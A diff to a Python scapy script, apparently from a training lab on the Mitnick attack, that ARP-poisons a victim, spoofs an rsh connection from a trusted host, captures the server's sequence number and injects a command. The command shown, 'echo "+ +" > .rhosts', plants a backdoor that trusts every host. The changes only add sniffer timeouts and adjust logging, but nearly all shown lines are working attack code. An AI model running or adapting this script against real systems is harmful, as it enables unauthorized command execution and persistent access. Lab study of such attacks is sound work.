@@ -30,9 +30,10 @@ BACKDOOR_COMMAND = 'echo "+ +" > .rhosts'
 # =====================================================================
 
 import logging, sys, time
-logging.getLogger("scapy").setLevel(logging.CRITICAL)   # hide harmless TLS-load noise
+logging.disable(logging.CRITICAL)      # mute scapy's harmless import-time noise
 from scapy.all import (IP, TCP, Raw, Ether, ARP, send, sendp, AsyncSniffer,
                        get_if_list, get_if_addr, get_if_hwaddr, getmacbyip, conf)
+logging.disable(logging.NOTSET)        # restore normal logging
 
 X_TERMINAL      = "10.9.0.5"    # victim, runs rshd on 514
 TRUSTED_SERVER  = "10.9.0.6"    # host we impersonate
@@ -40,6 +41,7 @@ RSH_PORT        = 514
 CLIENT_SRC_PORT = 1023
 CLIENT_ISN      = 1000
 STDERR_ISN      = 2000
+SNIFF_TIMEOUT   = 10
 
 if STDERR_PORT == 0:
     sys.exit("[!] Set STDERR_PORT first. Run:  cat /home/trainee/mitnick/your_port.txt\n"
@@ -75,13 +77,24 @@ def poison():
           pdst=X_TERMINAL, hwdst=XT_MAC), iface=IFACE, count=5, verbose=False)
 
 
+def grab(sniffer):
+    """Wait up to SNIFF_TIMEOUT for the sniffer's one packet, then stop it.
+    (This scapy's AsyncSniffer takes the timeout on join(), not in __init__.)"""
+    sniffer.join(timeout=SNIFF_TIMEOUT)
+    try:
+        sniffer.stop()
+    except Exception:
+        pass
+    return sniffer.results
+
+
 def hijack(command):
     print("\n[*] Forging rsh to run on x-terminal:", repr(command))
     poison()
     ipc = IP(src=TRUSTED_SERVER, dst=X_TERMINAL)
 
     # Arm the SYN-ACK sniffer BEFORE sending the SYN.
-    synack = AsyncSniffer(iface=IFACE, count=1, timeout=10,
+    synack = AsyncSniffer(iface=IFACE, count=1,
         lfilter=lambda p: (IP in p and TCP in p and p[IP].src == X_TERMINAL
                            and p[IP].dst == TRUSTED_SERVER
                            and p[TCP].sport == RSH_PORT and p[TCP].flags == "SA"))
@@ -91,7 +104,7 @@ def hijack(command):
     send(ipc / TCP(sport=CLIENT_SRC_PORT, dport=RSH_PORT, flags="S", seq=CLIENT_ISN),
          verbose=False)
 
-    pk = synack.join()
+    pk = grab(synack)
     if not pk:
         print("[!] No SYN-ACK captured - spoofing blocked or x-terminal unreachable.")
         return False
@@ -99,7 +112,7 @@ def hijack(command):
     print("[+] Captured SYN-ACK, server ISN =", server_isn)
 
     # Arm the stderr-SYN sniffer BEFORE sending the data packet.
-    stderr = AsyncSniffer(iface=IFACE, count=1, timeout=10,
+    stderr = AsyncSniffer(iface=IFACE, count=1,
         lfilter=lambda p: (IP in p and TCP in p and p[IP].src == X_TERMINAL
                            and p[TCP].dport == STDERR_PORT and p[TCP].flags == "S"))
     stderr.start(); time.sleep(0.3)
@@ -114,7 +127,7 @@ def hijack(command):
     print("[+] Sent ACK + rsh payload")
 
     # 3) answer x-terminal's second (stderr) connection so the command runs
-    s = stderr.join()
+    s = grab(stderr)
     if not s:
         print("[!] No stderr connection seen - the command may not have run.")
         return False
